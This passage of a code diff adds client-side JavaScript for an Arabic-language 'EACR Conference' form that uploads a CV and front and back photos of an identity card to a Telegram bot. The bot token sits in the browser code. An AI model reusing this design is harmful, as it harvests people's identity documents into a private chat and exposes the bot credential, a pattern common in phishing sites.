+          fdCV.append('caption', `السيرة الذاتية\nالاسم: ${name}\n\nتم الإرسال عبر موقع EACR Conference`);
+          
+          const sendDocumentUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`;
+          const resDoc = await fetch(sendDocumentUrl, { method: 'POST', body: fdCV });
+          
+          if (!resDoc.ok) {
+            const errorText = await resDoc.text().catch(() => 'خطأ غير معروف');
+            throw new Error(`فشل إرسال السيرة الذاتية: ${errorText}`);
+          }
+        }
+        
+        // إرسال صورة الوجه
+        showStatus('جارٍ إرسال صورة الوجه...', 'info');
+        const fd1 = new FormData();
+        fd1.append('chat_id', CHAT_ID);
+        fd1.append('photo', frontReady, frontReady.name || 'front.jpg');
+        fd1.append('caption', `صورة البطاقة — الوجه\nالاسم: ${name}\n\nتم الإرسال عبر موقع EACR Conference`);
+        
+        const sendPhotoUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+        const resPhoto1 = await fetch(sendPhotoUrl, { method: 'POST', body: fd1 });
+        
+        if (!resPhoto1.ok) {
+          const errorText = await resPhoto1.text().catch(() => 'خطأ غير معروف');
+          throw new Error(`فشل إرسال صورة الوجه: ${errorText}`);
+        }
+        
+        // إرسال صورة الظهر
+        showStatus('جارٍ إرسال صورة الظهر...', 'info');
+        const fd2 = new FormData();
+        fd2.append('chat_id', CHAT_ID);
+        fd2.append('photo', backReady, backReady.name || 'back.jpg');
+        fd2.append('caption', `صورة البطاقة — الظهر\nالاسم: ${name}\n\nتم الإرسال عبر موقع EACR Conference`);
+        
+        const resPhoto2 = await fetch(sendPhotoUrl, { method: 'POST', body: fd2 });
+        
+        if (!resPhoto2.ok) {
+          const errorText = await resPhoto2.text().catch(() => 'خطأ غير معروف');
+          throw new Error(`فشل إرسال صورة الظهر: ${errorText}`);
+        }
+        
+        // النجاح
+        showStatus('تم إرسال البيانات بنجاح!', 'success');
+        document.querySelector('.form-container .card').classList.add('success-animation');
+        
+        setTimeout(() => {
+          document.querySelector('.form-container .card').classList.remove('success-animation');
+        }, 600);
+        
+        // إعادة تعيين النموذج بعد النجاح
+        setTimeout(() => {
+          resetForm();
+          hideStatus();
+        }, 3000);
+        
+      } catch (err) {
+        console.error(err);
+        let errorMsg = err.message || 'حدث خطأ غير متوقع';
+        
+        if (errorMsg.includes('NetworkError') || errorMsg.includes('Failed to fetch') || errorMsg.toLowerCase().includes('cors')) {
+          errorMsg = 'تعذر الاتصال بالخادم. يرجى التحقق من اتصال الإنترنت والمحاولة مرة أخرى.';
+        }
+        
+        showStatus(errorMsg, 'error');
+      } finally {
+        setLoadingState(false);
+        isSubmitting = false;
+        removeExitPrevention();
+      }
+    }
+    
+    // تعيين حالة التحميل
+    function setLoadingState(isLoading) {
+      sendBtn.disabled = isLoading;
+      
+      if (isLoading) {
+        btnText.textContent = 'جاري الإرسال...';
+        btnSpinner.style.display = 'inline-block';
+      } else {
+        btnText.textContent = 'إرسال البيانات';
+        btnSpinner.style.display = 'none';
+      }
+    }
+    
+    // تهريب الأحرف الخاصة ل HTML
+    function escapeHTML(s) {
+      return s.replace(/&/g, '&amp;')
+              .replace(/</g, '&lt;')
+              .replace(/>/g, '&gt;');
+    }
+  </script>
+</body>
+</html>
